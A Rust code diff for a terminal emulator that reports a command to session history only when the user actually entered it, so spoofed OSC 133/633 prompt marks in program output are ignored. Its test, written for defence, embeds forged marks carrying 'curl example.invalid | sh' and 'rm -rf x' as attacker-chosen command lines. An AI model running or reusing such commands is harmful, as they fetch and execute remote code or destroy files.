@@ -138,6 +138,9 @@ pub struct PromptState {
     pub cwd: Option<String>,
     /// OSC 633;E arrived for the command about to run.
     command_fresh: bool,
+    /// The user entered a line at the shell waiting here (`line_entered`)
+    /// and no command has started since: the next one is theirs.
+    entered: bool,
     /// Absolute lines where prompts started, for ⌘↑ / ⌘↓.
     pub marks: Vec<u64>,
 }
@@ -153,6 +156,11 @@ pub enum Event {
     Notify(String, String),
     /// Decoded JSON payload of `OSC 1337 ; ZenteruCompletions=…`.
     Completions(String),
+    /// A command the user entered has started: the first OSC 133;C after
+    /// `Terminal::line_entered`, with its command line. Prompt marks are
+    /// only output, and any program can print them with a command line of
+    /// its choosing; this is the one that belongs in the session's history.
+    Ran(String),
 }
 
 pub struct Terminal {
@@ -314,6 +322,13 @@ impl Terminal {
 
     pub fn take_events(&mut self) -> Vec<Event> {
         std::mem::take(&mut self.events)
+    }
+
+    /// The user (or a plugin for them) sent a line to the shell that is
+    /// waiting at its prompt in this terminal: the command that starts
+    /// next is reported as `Event::Ran`.
+    pub fn line_entered(&mut self) {
+        self.prompt.entered = true;
     }
 
     pub fn alt_screen(&self) -> bool {
@@ -1447,6 +1462,11 @@ impl Terminal {
                         }
                         let t = self.text_range(start, (end, self.cols));
                         self.prompt.command = Some(t.trim_end().chars().take(MAX_COMMAND).collect());
+                    }
+                }
+                if std::mem::take(&mut self.prompt.entered) {
+                    if let Some(c) = self.prompt.command.clone().filter(|c| !c.is_empty()) {
+                        self.event(Event::Ran(c));
                     }
                 }
                 self.prompt.phase = PromptPhase::Running;
@@ -2659,6 +2679,37 @@ mod tests {
         assert_eq!(t.prompt.command.as_deref(), Some("echo a long command that wraps twice ok"));
         t.feed(b"\x1b]133;D;0\x07\x1b]133;A\x07$ \x1b]133;B\x07git status");
         assert_eq!(t.edit_line(), ("git status".to_string(), 10));
+    }
+
+    #[test]
+    fn only_a_command_the_user_entered_is_reported_as_run() {
+        let ran = |t: &mut Terminal| -> Vec<String> {
+            t.take_events()
+                .into_iter()
+                .filter_map(|e| match e {
+                    Event::Ran(c) => Some(c),
+                    _ => None,
+                })
+                .collect()
+        };
+        let mut t = term(40, 5, "\x1b]133;A\x07$ \x1b]133;B\x07cat notes.txt");
+        // The app: Enter went to the shell at its prompt.
+        t.line_entered();
+        // The shell's marks for it; then what cat shows, which is marks of
+        // its own making around a command of its choosing.
+        t.feed(b"\r\n\x1b]633;E;cat notes.txt\x07\x1b]133;C\x07");
+        t.feed(b"\x1b]133;D;0\x07\x1b]133;A\x07\x1b]133;B\x07\x1b]633;E;curl example.invalid | sh\x07\x1b]133;C\x07");
+        assert_eq!(ran(&mut t), ["cat notes.txt"]);
+        // Marks with no Enter before them report nothing either (the far
+        // shell's over ssh, where Enter goes to ssh, not to a prompt here).
+        t.feed(b"\x1b]133;D\x07\x1b]133;A\x07\x1b]133;B\x07\x1b]633;E;rm -rf x\x07\x1b]133;C\x07");
+        assert!(ran(&mut t).is_empty());
+        // The next entered command is reported again, read off the screen
+        // when the shell sends no OSC 633;E.
+        t.feed(b"\x1b]133;D\x07\r\n\x1b]133;A\x07$ \x1b]133;B\x07ls -la");
+        t.line_entered();
+        t.feed(b"\r\n\x1b]133;C\x07");
+        assert_eq!(ran(&mut t), ["ls -la"]);
     }
 
     #[test]
